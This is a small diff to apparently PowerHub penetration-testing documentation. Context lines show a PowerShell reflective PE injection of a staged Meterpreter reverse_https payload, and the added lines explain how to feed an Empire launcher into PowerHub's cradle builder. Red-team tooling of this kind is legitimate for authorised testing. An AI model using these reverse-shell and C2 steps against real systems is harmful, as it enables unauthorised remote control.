@@ -22,3 +22,7 @@ PS C:\Users\pentestuser> lhm ReflectivePEInjection; lhm meterpreter.exe|re
 ```
 
 It should be a staged Meterpreter to keep the binary sufficiently small. I usually use `windows/x64/meterpreter/reverse_https`.
+
+## Empire
+
+Add an Empire launcher to the clipboard, then choose the corresponding clipboard ID in the PowerHub cradle builder.
